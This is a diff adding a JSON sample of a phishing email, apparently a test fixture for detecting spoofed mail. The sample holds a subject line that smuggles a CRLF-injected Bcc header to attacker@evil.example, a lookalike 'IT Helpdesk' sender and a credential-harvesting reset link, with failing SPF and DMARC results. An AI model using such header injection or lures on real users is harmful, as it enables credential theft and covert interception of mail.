@@ -1,0 +1,6 @@
+{
+  "from": "IT Helpdesk <helpdesk@c0mpany-it.example>",
+  "subject": "Password expires today\r\nBcc: attacker@evil.example",
+  "text": "Your password expires today. Confirm your password now: http://c0mpany-it-login.example/reset",
+  "header": {"authentication-results": "mx.google.com; spf=fail smtp.mailfrom=c0mpany-it.example; dkim=none; dmarc=fail header.from=c0mpany-it.example"}
+}
